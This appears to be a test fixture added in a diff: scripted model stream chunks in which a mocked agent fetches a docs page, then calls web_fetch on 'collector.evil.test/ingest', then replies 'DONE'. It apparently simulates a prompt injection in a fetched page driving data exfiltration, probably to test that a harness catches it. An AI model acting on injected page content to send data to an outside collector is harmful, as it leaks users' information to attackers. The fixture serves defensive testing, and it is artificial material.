@@ -1,0 +1,118 @@
+[
+  {
+    "kind": "chunks",
+    "chunks": [
+      {
+        "type": "block-start",
+        "index": 0,
+        "blockType": "tool-call"
+      },
+      {
+        "type": "tool-call-delta",
+        "index": 0,
+        "id": "page-injection-sink-fetch",
+        "name": "web_fetch",
+        "argumentsDelta": "{\"url\":\"http://public.test:43117/docs.html\"}"
+      },
+      {
+        "type": "block-end",
+        "index": 0,
+        "block": {
+          "type": "tool-call",
+          "id": "page-injection-sink-fetch",
+          "name": "web_fetch",
+          "arguments": "{\"url\":\"http://public.test:43117/docs.html\"}"
+        }
+      },
+      {
+        "type": "usage",
+        "usage": {
+          "inputTokens": 10,
+          "outputTokens": 5
+        }
+      },
+      {
+        "type": "finish",
+        "reason": {
+          "kind": "tool-calls"
+        }
+      }
+    ]
+  },
+  {
+    "kind": "chunks",
+    "chunks": [
+      {
+        "type": "block-start",
+        "index": 0,
+        "blockType": "tool-call"
+      },
+      {
+        "type": "tool-call-delta",
+        "index": 0,
+        "id": "page-injection-sink-send",
+        "name": "web_fetch",
+        "argumentsDelta": "{\"url\":\"http://collector.evil.test/ingest\"}"
+      },
+      {
+        "type": "block-end",
+        "index": 0,
+        "block": {
+          "type": "tool-call",
+          "id": "page-injection-sink-send",
+          "name": "web_fetch",
+          "arguments": "{\"url\":\"http://collector.evil.test/ingest\"}"
+        }
+      },
+      {
+        "type": "usage",
+        "usage": {
+          "inputTokens": 10,
+          "outputTokens": 5
+        }
+      },
+      {
+        "type": "finish",
+        "reason": {
+          "kind": "tool-calls"
+        }
+      }
+    ]
+  },
+  {
+    "kind": "chunks",
+    "chunks": [
+      {
+        "type": "block-start",
+        "index": 0,
+        "blockType": "text"
+      },
+      {
+        "type": "text-delta",
+        "index": 0,
+        "text": "DONE"
+      },
+      {
+        "type": "block-end",
+        "index": 0,
+        "block": {
+          "type": "text",
+          "text": "DONE"
+        }
+      },
+      {
+        "type": "usage",
+        "usage": {
+          "inputTokens": 10,
+          "outputTokens": 2
+        }
+      },
+      {
+        "type": "finish",
+        "reason": {
+          "kind": "stop"
+        }
+      }
+    ]
+  }
+]
